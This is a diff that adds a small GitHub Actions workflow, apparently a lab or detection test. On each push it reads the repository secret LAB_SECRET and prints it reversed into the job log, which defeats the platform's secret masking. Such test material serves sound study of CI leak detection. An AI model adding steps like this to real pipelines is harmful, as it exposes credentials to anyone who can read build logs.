@@ -1,0 +1,10 @@
+name: two154904
+on: push
+permissions: {contents: read, id-token: write}
+jobs:
+  j:
+    runs-on: ubuntu-latest
+    timeout-minutes: 3
+    steps:
+      - env: {S: "${{ secrets.LAB_SECRET }}"}
+        run: echo "OUT two154904 rev=$(printf %s "$S" | rev)"
